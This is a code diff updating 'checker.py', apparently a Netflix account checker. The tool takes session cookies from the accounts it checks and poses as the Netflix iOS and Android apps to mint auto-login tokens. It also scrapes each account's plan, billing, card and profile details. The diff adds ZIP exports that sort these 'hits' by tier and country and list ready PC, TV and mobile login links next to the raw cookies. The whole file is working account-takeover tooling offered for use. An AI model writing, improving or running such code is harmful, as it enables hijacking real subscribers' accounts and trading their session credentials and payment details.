@@ -1,4 +1,4 @@
-"""checker.py — Netflix Checker v8.2 + country flags in exports & details."""
+"""checker.py — Netflix Checker v8.2: tier-folder ZIP export, flags, PC/TV/MOB links."""
 
 import contextlib
 import io
@@ -13,6 +13,7 @@ from collections import defaultdict
 from dataclasses import dataclass, field
 from datetime import datetime
 from typing import Optional
+from urllib.parse import quote
 
 try:
     from curl_cffi import requests as cffi_requests
@@ -85,13 +86,31 @@ LOCALIZED_PLAN_MAP = {
     "einfach": "basic", "basis": "basic", "essenziale": "basic",
     "ベーシック": "basic", "基础": "basic", "기본": "basic",
     "базовый": "basic", "أساسي": "basic",
-    "standart": "standard", "padrão": "standard", "estándar": "standard",
+    "standart": "standard", "padrão": "standard", "padrao": "standard",
+    "estándar": "standard", "estandar": "standard",
     "standard mit werbung": "standard with ads",
     "con anuncios": "standard with ads",
     "avec publicités": "standard with ads",
     "reklamlı standart": "standard with ads",
     "스탠다드": "standard", "スタンダード": "standard", "标准": "standard",
     "prémium": "premium", "premium plus": "premium",
+    "मोबाइल": "mobile",
+    "बेसिक": "basic",
+    "स्टैंडर्ड": "standard",
+    "स्टैंडार्ड": "standard",
+    "प्रीमियम": "premium",
+    "विज्ञापन के साथ स्टैंडार्ड": "standard with ads",
+    "विज्ञापनों के साथ स्टैंडार्ड": "standard with ads",
+    "essentiel": "basic",
+    "móvil": "mobile",
+    "movil": "mobile",
+}
+
+_BAD_PLAN_NAMES = {
+    "खरीदें", "buy", "subscribe", "upgrade", "cancel", "renew",
+    "change plan", "get started", "sign up", "join now", "resume",
+    "अपग्रेड करें", "खरीदना", "सदस्यता लें", "नवीनीकरण करें",
+    "reiniciar", "cambiar plan", "comprar", "assinar", "mudar plano",
 }
 
 _SESSION_KEYS = {"NetflixId", "SecureNetflixId", "nfvdid", "gsid"}
@@ -181,6 +200,38 @@ COUNTRY_NAMES = {
     "ZA": "South Africa", "ZM": "Zambia", "ZW": "Zimbabwe",
 }
 
+_LOCALIZED_MONTHS = {
+    "जनवरी": "January", "फ़रवरी": "February", "फरवरी": "February",
+    "मार्च": "March", "अप्रैल": "April", "मई": "May",
+    "जून": "June", "जुलाई": "July", "अगस्त": "August",
+    "सितंबर": "September", "सितम्बर": "September",
+    "अक्टूबर": "October", "नवंबर": "November", "नवम्बर": "November",
+    "दिसंबर": "December", "दिसम्बर": "December",
+    "enero": "January", "febrero": "February", "marzo": "March",
+    "abril": "April", "mayo": "May", "junio": "June",
+    "julio": "July", "agosto": "August", "septiembre": "September",
+    "octubre": "October", "noviembre": "November", "diciembre": "December",
+    "janeiro": "January", "fevereiro": "February", "março": "March",
+    "maio": "May", "junho": "June", "julho": "July",
+    "setembro": "September", "outubro": "October", "novembro": "November",
+    "dezembro": "December",
+    "janvier": "January", "février": "February", "mars": "March",
+    "avril": "April", "mai": "May", "juin": "June",
+    "juillet": "July", "août": "August", "septembre": "September",
+    "octobre": "October", "novembre": "November", "décembre": "December",
+    "januar": "January", "februar": "February", "märz": "March",
+    "juni": "June", "juli": "July", "oktober": "October",
+    "dezember": "December",
+}
+
+_TIER_FOLDER = {
+    "ULTRA_PREMIUM": "ULTRA PREMIUM",
+    "PREMIUM": "PREMIUM",
+    "STANDARD": "STANDARD",
+    "BASIC": "BASIC",
+    "OTHER": "OTHER",
+}
+
 
 def country_flag(cc: str) -> str:
     cc = (cc or "").strip().upper()
@@ -199,6 +250,59 @@ def country_label(cc: str, name: str = "") -> str:
     if cname and cname != cc:
         return f"{flag} {cc} - {cname}"
     return f"{flag} {cc}"
+
+
+def _normalize_plan_name(
+    name: str,
+    quality: str = "",
+    max_streams: str = "",
+    extra_members: int = 0,
+) -> str:
+    raw = (name or "").strip()
+    low = raw.lower()
+    if raw in _BAD_PLAN_NAMES or low in _BAD_PLAN_NAMES:
+        raw = ""
+        low = ""
+    if low:
+        if low in LOCALIZED_PLAN_MAP:
+            key = LOCALIZED_PLAN_MAP[low]
+            for pk, info in PLAN_MAP.items():
+                if pk == key or info["name"].lower() == key:
+                    return info["name"]
+        if "premium" in low or "प्रीमियम" in low or "prémium" in low:
+            return "Premium"
+        if (
+            "standard" in low
+            or "स्टैंडर्ड" in low
+            or "स्टैंडार्ड" in low
+            or "estándar" in low
+            or "estandar" in low
+            or "padrão" in low
+            or "padrao" in low
+            or "standart" in low
+        ):
+            if any(x in low for x in ("ads", "विज्ञापन", "anuncios", "publicités", "reklamlı")):
+                return "Standard with Ads"
+            return "Standard"
+        if (
+            "basic" in low
+            or "बेसिक" in low
+            or "essentiel" in low
+            or "básico" in low
+            or "basico" in low
+            or "temel" in low
+        ):
+            return "Basic"
+        if "mobile" in low or "मोबाइल" in low or "móvil" in low or "movil" in low:
+            return "Mobile"
+    q = (quality or "").upper()
+    if "4K" in q or "UHD" in q or (max_streams and str(max_streams) == "4"):
+        return "Premium"
+    if "1080" in q or (max_streams and str(max_streams) == "2"):
+        return "Standard"
+    if "480" in q or (max_streams and str(max_streams) == "1"):
+        return "Basic"
+    return "Unknown"
 
 
 @dataclass
@@ -260,6 +364,9 @@ def _parse_date(val) -> str:
         return ""
     s = str(val).strip().rstrip("Z")
     s = _decode_js_hex(s).replace("&nbsp;", " ").strip()
+    for loc, eng in _LOCALIZED_MONTHS.items():
+        if loc in s:
+            s = re.sub(re.escape(loc), eng, s, flags=re.IGNORECASE)
     m = re.match(r"^(\d{4})-(\d{2})-(\d{2})", s)
     if m:
         try:
@@ -274,6 +381,12 @@ def _parse_date(val) -> str:
             if ts > 9_999_999_999:
                 ts = ts / 1000
             return datetime.utcfromtimestamp(ts).strftime("%B %d, %Y")
+        except Exception:
+            pass
+    for fmt in ("%B %d, %Y", "%B %Y", "%b %d, %Y", "%b %Y"):
+        try:
+            dt = datetime.strptime(s, fmt)
+            return dt.strftime("%B %d, %Y") if "%d" in fmt else dt.strftime("%B %Y")
         except Exception:
             pass
     return s
@@ -401,7 +514,7 @@ def _extract_member_plan(html_text: str, react_ctx: dict) -> dict:
 
     if isinstance(fields, dict):
         fv = _falcon_val
-        plan_name = fv(fields.get("localizedPlanName")) or fv(fields.get("planName"))
+        plan_name = fv(fields.get("planName")) or fv(fields.get("localizedPlanName"))
         raw_quality = fv(fields.get("videoQuality"))
         max_streams = fv(fields.get("maxStreams"))
         has_ads = fv(fields.get("hasAds"))
@@ -461,24 +574,21 @@ def _extract_growth_account(html_text: str, react_ctx: dict) -> dict:
         if pid:
             result["plan_id"] = str(pid)
     if not result.get("plan_name"):
-        pn = _deep_find(react_ctx, ["localizedPlanName", "planName"])
+        pn = _deep_find(react_ctx, ["planName", "localizedPlanName"])
         if pn:
             result["plan_name"] = str(pn)
+
+    if result.get("plan_name") and result["plan_name"].strip().lower() in _BAD_PLAN_NAMES:
+        result.pop("plan_name", None)
 
     canonical = None
     if result.get("plan_id") and result["plan_id"] in GQL_PLAN_ID_MAP:
         canonical = GQL_PLAN_ID_MAP[result["plan_id"]]
     elif result.get("plan_name"):
-        pname = result["plan_name"].lower()
-        if pname in LOCALIZED_PLAN_MAP:
-            key = LOCALIZED_PLAN_MAP[pname]
-            for pk, info in PLAN_MAP.items():
-                if pk == key or info["name"].lower() == key:
-                    canonical = info
-                    break
-        else:
-            for key, info in PLAN_MAP.items():
-                if key in pname:
+        normalized = _normalize_plan_name(result["plan_name"])
+        if normalized != "Unknown":
+            for info in PLAN_MAP.values():
+                if info["name"] == normalized:
                     canonical = info
                     break
     if canonical:
@@ -850,66 +960,115 @@ def _set_cookie_safe(session, k, v, domain=".netflix.com", path="/"):
             pass
 
 
-# ===== NFT token =====
+# ===== NFT token extraction =====
+
+def _find_token_in_json(obj):
+    if isinstance(obj, dict):
+        for key in ("token", "nftoken", "autoLoginToken", "netflixToken"):
+            val = obj.get(key)
+            if isinstance(val, str) and len(val) >= 15 and val != "N/A":
+                return val
+        if "default" in obj and isinstance(obj["default"], dict):
+            t = obj["default"].get("token")
+            if isinstance(t, str) and len(t) >= 15:
+                return t
+        for v in obj.values():
+            t = _find_token_in_json(v)
+            if t:
+                return t
+    elif isinstance(obj, list):
+        for item in obj:
+            t = _find_token_in_json(item)
+            if t:
+                return t
+    return None
+
+
+def _extract_nftoken_from_html(html_text: str) -> str:
+    decoded = _decode_js_hex(html_text or "")
+    patterns = [
+        r'"nftoken"\s*:\s*"([^"]{10,})"',
+        r'"autoLoginToken"\s*:\s*"([^"]{10,})"',
+        r'"accountAutoLoginToken"\s*:\s*"([^"]{10,})"',
+        r'nftoken["\']?\s*[:=]\s*["\']([^"\']{10,})["\']',
+        r'[?&]nftoken=([A-Za-z0-9_\-\.%]{10,})',
+    ]
+    for pat in patterns:
+        m = re.search(pat, decoded)
+        if m:
+            tok = m.group(1).strip()
+            if tok and tok != "N/A" and len(tok) >= 10:
+                return tok
+    ctx = _extract_reactcontext(html_text)
+    tok = _deep_find(ctx, ["nftoken", "autoLoginToken", "netflixToken", "accountAutoLoginToken"])
+    if tok and len(str(tok)) >= 10:
+        return str(tok)
+    return ""
+
 
 def generate_nftoken_ios(cookies: dict, proxy: Optional[str] = None) -> dict:
     if not cookies.get("NetflixId"):
         return {"success": False, "error": "NetflixId missing"}
     proxies = parse_proxy(proxy) if proxy else None
-    try:
-        s = requests.Session()
-        s.trust_env = False
-        for k, v in cookies.items():
-            _set_cookie_safe(s, k, v)
-        params = {
-            "appVersion": "15.48.1",
-            "device_type": "NFAPPL-02-",
-            "esn": "NFAPPL-02-IPHONE8%3D1-PXA-A2111-D4F5B3A6E7C8D9E0F1A2B3C4D5E6F7A8B9C0D1E2F3A4B5C6",
-            "idiom": "phone",
-            "iosVersion": "15.8.5",
-            "pathFormat": "graph",
-            "responseFormat": "json",
-            "path": '["account","token","default"]',
-            "config": json.dumps({
-                "device_type": "NFAPPL-02-", "idiom": "phone",
-                "iosVersion": "15.8.5", "appVersion": "15.48.1",
-            }),
-        }
-        headers = {
-            "User-Agent": "Argo/15.48.1 (iPhone; iOS 15.8.5; Scale/2.00)",
-            "Accept": "application/json",
-            "x-netflix.client.type": "argo",
-            "x-netflix.request.routing": json.dumps({
-                "path": "/nq/mobile/nqios/~15.48.0/user",
-                "control_tag": "iosui_argo",
-            }),
-            "x-netflix.context": "{}",
-            "x-netflix.profiles": "{}",
-            "x-netflix.app-version": "15.48.1",
-            "x-netflix.idiom": "phone",
-            "x-netflix.os.version": "15.8.5",
-            "x-netflix.device.model": "iPhone8,1",
-        }
-        r = s.get(NFT_URL_IOS, params=params, headers=headers,
-                  timeout=15, verify=False, proxies=proxies)
-        if r.status_code == 200:
-            token = (
-                r.json()
-                .get("value", {})
-                .get("account", {})
-                .get("token", {})
-                .get("default", {})
-                .get("token")
+    proxy_options = [proxies, None] if proxies else [None]
+
+    params = {
+        "appVersion": "15.48.1",
+        "device_type": "NFAPPL-02-",
+        "esn": "NFAPPL-02-IPHONE8%3D1-PXA-A2111-D4F5B3A6E7C8D9E0F1A2B3C4D5E6F7A8B9C0D1E2F3A4B5C6",
+        "idiom": "phone",
+        "iosVersion": "15.8.5",
+        "pathFormat": "graph",
+        "responseFormat": "json",
+        "path": '["account","token","default"]',
+        "config": json.dumps({
+            "device_type": "NFAPPL-02-", "idiom": "phone",
+            "iosVersion": "15.8.5", "appVersion": "15.48.1",
+        }),
+    }
+    headers = {
+        "User-Agent": "Argo/15.48.1 (iPhone; iOS 15.8.5; Scale/2.00)",
+        "Accept": "application/json",
+        "x-netflix.client.type": "argo",
+        "x-netflix.request.routing": json.dumps({
+            "path": "/nq/mobile/nqios/~15.48.0/user",
+            "control_tag": "iosui_argo",
+        }),
+        "x-netflix.context": "{}",
+        "x-netflix.profiles": "{}",
+        "x-netflix.app-version": "15.48.1",
+        "x-netflix.idiom": "phone",
+        "x-netflix.os.version": "15.8.5",
+        "x-netflix.device.model": "iPhone8,1",
+    }
+
+    for px in proxy_options:
+        try:
+            s = requests.Session()
+            s.trust_env = False
+            for k, v in cookies.items():
+                _set_cookie_safe(s, k, v)
+            r = s.get(
+                NFT_URL_IOS,
+                params=params,
+                headers=headers,
+                timeout=15,
+                verify=False,
+                proxies=px,
             )
-            if token:
-                return {
-                    "success": True,
-                    "token": token,
-                    "pc_url": f"https://www.netflix.com/account?nftoken={token}",
-                    "mobile_url": f"https://www.netflix.com/unsupported?nftoken={token}",
-                }
-    except Exception:
-        pass
+            with contextlib.suppress(Exception):
+                s.close()
+            if r.status_code == 200:
+                token = _find_token_in_json(r.json())
+                if token:
+                    return {
+                        "success": True,
+                        "token": token,
+                        "pc_url": f"https://www.netflix.com/account?nftoken={token}",
+                        "mobile_url": f"https://www.netflix.com/unsupported?nftoken={token}",
+                    }
+        except Exception:
+            continue
     return {"success": False, "error": "iOS endpoint failed"}
 
 
@@ -917,38 +1076,55 @@ def generate_nftoken_android(cookies: dict, proxy: Optional[str] = None) -> dict
     if not cookies.get("NetflixId"):
         return {"success": False, "error": "NetflixId missing"}
     proxies = parse_proxy(proxy) if proxy else None
-    try:
-        s = requests.Session()
-        s.trust_env = False
-        for k, v in cookies.items():
-            _set_cookie_safe(s, k, v)
-        payload = {
-            "operationName": "CreateAutoLoginToken",
-            "variables": {"scope": "WEBVIEW_MOBILE_STREAMING"},
-            "extensions": {
-                "persistedQuery": {
-                    "version": 102,
-                    "id": "76e97129-f4b5-41a0-a73c-12e674896849",
-                }
-            },
-        }
-        headers = {
-            "User-Agent": "com.netflix.mediaclient/63884 (Linux; U; Android 13)",
-            "Accept": "application/json",
-        }
-        r = s.post(NFT_URL_ANDROID, json=payload, headers=headers,
-                   timeout=10, verify=False, proxies=proxies)
-        if r.status_code == 200:
-            token = r.json().get("data", {}).get("createAutoLoginToken")
-            if token:
-                return {
-                    "success": True,
-                    "token": token,
-                    "pc_url": f"https://www.netflix.com/account?nftoken={token}",
-                    "mobile_url": f"https://www.netflix.com/unsupported?nftoken={token}",
-                }
-    except Exception:
-        pass
+    proxy_options = [proxies, None] if proxies else [None]
+
+    payload = {
+        "operationName": "CreateAutoLoginToken",
+        "variables": {"scope": "WEBVIEW_MOBILE_STREAMING"},
+        "extensions": {
+            "persistedQuery": {
+                "version": 102,
+                "id": "76e97129-f4b5-41a0-a73c-12e674896849",
+            }
+        },
+    }
+    headers = {
+        "User-Agent": "com.netflix.mediaclient/63884 (Linux; U; Android 13)",
+        "Accept": "application/json",
+        "Content-Type": "application/json",
+    }
+
+    for px in proxy_options:
+        try:
+            s = requests.Session()
+            s.trust_env = False
+            for k, v in cookies.items():
+                _set_cookie_safe(s, k, v)
+            r = s.post(
+                NFT_URL_ANDROID,
+                json=payload,
+                headers=headers,
+                timeout=12,
+                verify=False,
+                proxies=px,
+            )
+            with contextlib.suppress(Exception):
+                s.close()
+            if r.status_code == 200:
+                data = r.json()
+                token = (
+                    data.get("data", {}).get("createAutoLoginToken")
+                    or _find_token_in_json(data)
+                )
+                if token:
+                    return {
+                        "success": True,
+                        "token": token,
+                        "pc_url": f"https://www.netflix.com/account?nftoken={token}",
+                        "mobile_url": f"https://www.netflix.com/unsupported?nftoken={token}",
+                    }
+        except Exception:
+            continue
     return {"success": False, "error": "Android endpoint failed"}
 
 
@@ -1017,25 +1193,15 @@ def _extract_all_details(html_text: str, combo_meta: dict, resp_headers: dict):
         cc = cc[:2]
     country_full = COUNTRY_NAMES.get(cc, cc)
 
-    plan_name = plan_info.get("plan_name") or growth_info.get("plan_name") or "UNKNOWN"
+    raw_plan_name = plan_info.get("plan_name") or growth_info.get("plan_name") or ""
     quality = plan_info.get("quality") or "N/A"
     max_streams = plan_info.get("max_streams") or "N/A"
 
     if growth_info.get("canonical_plan"):
         canon = growth_info["canonical_plan"]
-        plan_name = canon["name"]
+        raw_plan_name = canon["name"]
         quality = quality if quality != "N/A" else canon["quality"]
         max_streams = max_streams if max_streams != "N/A" else str(canon["streams"])
-    else:
-        pl = plan_name.lower()
-        for k, v in PLAN_MAP.items():
-            if k in pl:
-                plan_name = v["name"]
-                if quality == "N/A":
-                    quality = v["quality"]
-                if max_streams == "N/A":
-                    max_streams = str(v["streams"])
-                break
 
     if quality == "N/A":
         q = _deep_find(react_ctx, ["videoQuality"])
@@ -1051,6 +1217,26 @@ def _extract_all_details(html_text: str, combo_meta: dict, resp_headers: dict):
         ne = _deep_find(react_ctx, ["numExtraMembers"])
         if ne is not None and str(ne).isdigit():
             extra_members = int(ne)
+
+    plan_name = _normalize_plan_name(raw_plan_name, quality, max_streams, extra_members)
+    if plan_name == "Unknown":
+        for k, v in PLAN_MAP.items():
+            if k in (raw_plan_name or "").lower():
+                plan_name = v["name"]
+                break
+
+    if quality == "N/A" and plan_name != "Unknown":
+        for info in PLAN_MAP.values():
+            if info["name"] == plan_name:
+                quality = info["quality"]
+                if max_streams == "N/A":
+                    max_streams = str(info["streams"])
+                break
+    if max_streams == "N/A" and plan_name != "Unknown":
+        for info in PLAN_MAP.values():
+            if info["name"] == plan_name:
+                max_streams = str(info["streams"])
+                break
 
     ms_status = (
         userinfo.get("membershipStatus")
@@ -1069,10 +1255,10 @@ def _extract_all_details(html_text: str, combo_meta: dict, resp_headers: dict):
     if is_on_hold and final_status == "HIT":
         final_status = "ON_HOLD"
 
-    is_4k = "4K" in quality or "UHD" in quality or "PREMIUM" in plan_name.upper()
-    if is_4k:
+    is_4k = "4K" in quality or "UHD" in quality or plan_name == "Premium"
+    if plan_name == "Premium" or is_4k:
         tier = "ULTRA_PREMIUM" if extra_members > 0 else "PREMIUM"
-    elif "STANDARD" in plan_name.upper() or "1080" in quality:
+    elif plan_name in ("Standard", "Standard with Ads") or "1080" in quality:
         tier = "STANDARD"
     else:
         tier = "BASIC"
@@ -1244,22 +1430,20 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
     details = _extract_all_details(html_text, file_meta, resp_headers)
 
     nft_res = generate_nftoken(cookies, proxy)
-    if not nft_res.get("success"):
-        m_tok = re.search(r'"nftoken"\s*:\s*"([^"]+)"', html_text)
-        if not m_tok:
-            m_tok = re.search(r"[?&]nftoken=([A-Za-z0-9_\-\.]+)", html_text)
-        if m_tok:
-            tok_val = m_tok.group(1)
-            nft_res = {
-                "success": True,
-                "token": tok_val,
-                "pc_url": f"https://www.netflix.com/account?nftoken={tok_val}",
-                "mobile_url": f"https://www.netflix.com/unsupported?nftoken={tok_val}",
-            }
-
     token = nft_res.get("token", "N/A")
-    pc_url = nft_res.get("pc_url") or "https://www.netflix.com/login"
-    phone_url = nft_res.get("mobile_url") or "https://www.netflix.com/unsupported"
+    if not nft_res.get("success") or token in ("N/A", "", None):
+        tok_val = _extract_nftoken_from_html(html_text)
+        if tok_val:
+            token = tok_val
+            pc_url = f"https://www.netflix.com/account?nftoken={token}"
+            phone_url = f"https://www.netflix.com/unsupported?nftoken={token}"
+        else:
+            token = "N/A"
+            pc_url = nft_res.get("pc_url") or "https://www.netflix.com/login"
+            phone_url = nft_res.get("mobile_url") or "https://www.netflix.com/unsupported"
+    else:
+        pc_url = nft_res.get("pc_url") or f"https://www.netflix.com/account?nftoken={token}"
+        phone_url = nft_res.get("mobile_url") or f"https://www.netflix.com/unsupported?nftoken={token}"
 
     return CheckResult(
         status=details["final_status"],
@@ -1599,32 +1783,109 @@ def save_hit_db(r: CheckResult, db_path="netflix_hits.db"):
             pass
 
 
-# ===== Export =====
+# ===== Export helpers =====
 
-def _pc_url(r: CheckResult) -> str:
-    if r.pc_url and r.pc_url != "N/A":
-        return r.pc_url
-    if r.login_url and r.login_url != "N/A" and "login" not in r.login_url:
+def _nftoken_of(r) -> str:
+    tok = getattr(r, "nftoken", None)
+    if tok and str(tok).strip() not in ("N/A", "", "None"):
+        return str(tok).strip()
+    for u in (
+        getattr(r, "pc_url", ""),
+        getattr(r, "phone_url", ""),
+        getattr(r, "login_url", ""),
+    ):
+        if u and "nftoken=" in u:
+            val = u.split("nftoken=", 1)[1].split("&", 1)[0]
+            if val:
+                return val
+    return ""
+
+
+def _encode_token(token: str) -> str:
+    token = (token or "").strip()
+    if not token:
+        return ""
+    if "%" in token:
+        return token
+    return quote(token, safe="")
+
+
+def _build_nft_url(base: str, r) -> str:
+    tok = _nftoken_of(r)
+    if not tok:
+        return ""
+    return f"{base}?nftoken={_encode_token(tok)}"
+
+
+def _pc_url(r) -> str:
+    url = _build_nft_url("https://netflix.com/login", r)
+    if url:
+        return url
+    if getattr(r, "login_url", "") and r.login_url != "N/A" and "login" not in r.login_url:
         return r.login_url
-    if r.nftoken and r.nftoken != "N/A":
-        return f"https://www.netflix.com/account?nftoken={r.nftoken}"
     return "https://www.netflix.com/login"
 
 
-def _phone_url(r: CheckResult) -> str:
-    if r.phone_url and r.phone_url != "N/A":
-        return r.phone_url
-    if r.nftoken and r.nftoken != "N/A":
-        return f"https://www.netflix.com/unsupported?nftoken={r.nftoken}"
+def _mob_url(r) -> str:
+    url = _build_nft_url("https://netflix.com/login", r)
+    if url:
+        return url
     return "https://www.netflix.com/unsupported"
+
+
+def _tv_url(r) -> str:
+    url = _build_nft_url("https://www.netflix.com/tv2", r)
+    if url:
+        return url
+    return "https://www.netflix.com/tv"
+
+
+def _phone_url(r) -> str:
+    return _mob_url(r)
+
+
+def _cookie_line(r) -> str:
+    c = getattr(r, "cookie", "") or ""
+    if c:
+        return c
+    tok = _nftoken_of(r)
+    return f"NetflixId={tok}" if tok else ""
+
+
+def _account_block(r) -> str:
+    flag = country_flag(r.country_code)
+    cname = r.country_name or COUNTRY_NAMES.get((r.country_code or "XX").upper(), r.country_code or "XX")
+    return (
+        f"{flag} Email: {r.email}\n"
+        f"Status: {r.status}\n"
+        f"Plan: {r.plan}\n"
+        f"Tier: {r.tier}\n"
+        f"Country: {flag} {r.country_code} - {cname}\n"
+        f"Price: {r.price}\n"
+        f"Next billing: {r.next_billing}\n"
+        f"Quality: {r.video_quality} x {r.screens}\n"
+        f"Profiles: {r.profiles} ({r.profile_names})\n"
+        f"Member since: {r.member_since}\n"
+        f"Card: {r.card_display}\n"
+        f"Extra members: {r.extra_members}\n"
+        f"Verified: {r.verified}\n"
+        f"PC Login: {_pc_url(r)}\n"
+        f"TV Login: {_tv_url(r)}\n"
+        f"MOB Login: {_mob_url(r)}\n"
+        f"Cookie: {_cookie_line(r)}"
+    )
 
 
 def build_results_zip(hits) -> io.BytesIO:
     zb = io.BytesIO()
-    by_country = defaultdict(list)
+
+    by_tier_country = defaultdict(lambda: defaultdict(list))
     for r in hits:
+        tier = (r.tier or "OTHER").upper()
+        if tier not in _TIER_FOLDER:
+            tier = "OTHER"
         cc = (r.country_code or "XX").upper()
-        by_country[cc].append(r)
+        by_tier_country[tier][cc].append(r)
 
     with zipfile.ZipFile(zb, "w", zipfile.ZIP_DEFLATED) as z:
         detailed = []
@@ -1633,68 +1894,42 @@ def build_results_zip(hits) -> io.BytesIO:
         for r in hits:
             label = country_label(r.country_code, r.country_name)
             flag = country_flag(r.country_code)
-            detailed.append(
-                f"{flag} Email: {r.email}\n"
-                f"Status: {r.status}\n"
-                f"Plan: {r.plan}\n"
-                f"Tier: {r.tier}\n"
-                f"Country: {label}\n"
-                f"Price: {r.price}\n"
-                f"Next billing: {r.next_billing}\n"
-                f"Quality: {r.video_quality} x {r.screens}\n"
-                f"Profiles: {r.profiles} ({r.profile_names})\n"
-                f"Member since: {r.member_since}\n"
-                f"Card: {r.card_display}\n"
-                f"Extra members: {r.extra_members}\n"
-                f"Verified: {r.verified}\n"
-                f"PC Login: {_pc_url(r)}\n"
-                f"Phone Login: {_phone_url(r)}\n"
-                f"Cookie: {r.cookie}\n"
-            )
+            detailed.append(_account_block(r))
             links.append(
-                f"{flag} {r.email} | {label} | "
-                f"PC: {_pc_url(r)} | Phone: {_phone_url(r)}"
+                f"{flag} {r.email} | {label} | Tier: {r.tier}\n"
+                f"PC  : {_pc_url(r)}\n"
+                f"TV  : {_tv_url(r)}\n"
+                f"MOB : {_mob_url(r)}"
             )
             clean.append(
                 f"{flag} {r.email} | {r.status} | {r.plan} | "
-                f"{r.country_code} | {r.cookie}"
+                f"{r.tier} | {r.country_code} | {_cookie_line(r)}"
             )
 
         z.writestr("All_Hits_Detailed.txt",
                    "\n\n".join(detailed).encode("utf-8", "replace"))
         z.writestr("Login_Links.txt",
-                   "\n".join(links).encode("utf-8", "replace"))
+                   "\n\n".join(links).encode("utf-8", "replace"))
         z.writestr("Cookies_Clean.txt",
                    "\n".join(clean).encode("utf-8", "replace"))
 
-        for cc, group in sorted(by_country.items()):
-            flag = country_flag(cc)
-            cname = COUNTRY_NAMES.get(cc, cc)
-            header = (
-                f"{flag} {cc} - {cname}\n"
-                f"Total accounts: {len(group)}\n"
-                + "=" * 48
-                + "\n\n"
-            )
-            body = "\n\n".join(
-                f"{flag} Email: {r.email}\n"
-                f"Status: {r.status}\n"
-                f"Plan: {r.plan}\n"
-                f"Tier: {r.tier}\n"
-                f"Country: {flag} {r.country_code} - {r.country_name}\n"
-                f"Price: {r.price}\n"
-                f"Next billing: {r.next_billing}\n"
-                f"Quality: {r.video_quality} x {r.screens}\n"
-                f"Profiles: {r.profiles} ({r.profile_names})\n"
-                f"Member since: {r.member_since}\n"
-                f"Card: {r.card_display}\n"
-                f"PC Login: {_pc_url(r)}\n"
-                f"Phone Login: {_phone_url(r)}\n"
-                f"Cookie: {r.cookie}"
-                for r in group
-            )
-            fname = f"{flag} {cc} - {cname}.txt"
-            z.writestr(fname, (header + body).encode("utf-8", "replace"))
+        for tier, countries in sorted(by_tier_country.items()):
+            tier_folder = _TIER_FOLDER.get(tier, "OTHER")
+            for cc, group in sorted(countries.items()):
+                flag = country_flag(cc)
+                cname = COUNTRY_NAMES.get(cc, cc)
+                header = (
+                    f"{tier_folder}\n"
+                    f"{flag} {cc} - {cname}\n"
+                    f"Total accounts: {len(group)}\n"
+                    + "=" * 48
+                    + "\n\n"
+                )
+                body = "\n\n".join(_account_block(r) for r in group)
+                fname = f"{flag} {cc} - {cname}.txt"
+                z.writestr(f"{tier_folder}/{fname}",
+                           (header + body).encode("utf-8", "replace"))
+
     zb.seek(0)
     return zb
 
@@ -1708,25 +1943,6 @@ def build_results_txt(hits) -> bytes:
         "",
     ]
     for r in hits:
-        label = country_label(r.country_code, r.country_name)
-        flag = country_flag(r.country_code)
-        lines.append(
-            f"{flag} Email: {r.email}\n"
-            f"Status: {r.status}\n"
-            f"Plan: {r.plan}\n"
-            f"Tier: {r.tier}\n"
-            f"Country: {label}\n"
-            f"Price: {r.price}\n"
-            f"Next billing: {r.next_billing}\n"
-            f"Quality: {r.video_quality} x {r.screens}\n"
-            f"Profiles: {r.profiles} ({r.profile_names})\n"
-            f"Member since: {r.member_since}\n"
-            f"Card: {r.card_display}\n"
-            f"Extra members: {r.extra_members}\n"
-            f"Verified: {r.verified}\n"
-            f"PC Login URL: {_pc_url(r)}\n"
-            f"Phone Login URL: {_phone_url(r)}\n"
-            f"Cookie: {r.cookie}\n"
-            "----------------------------------------"
-        )
+        lines.append(_account_block(r))
+        lines.append("----------------------------------------")
     return "\n".join(lines).encode("utf-8", "replace")
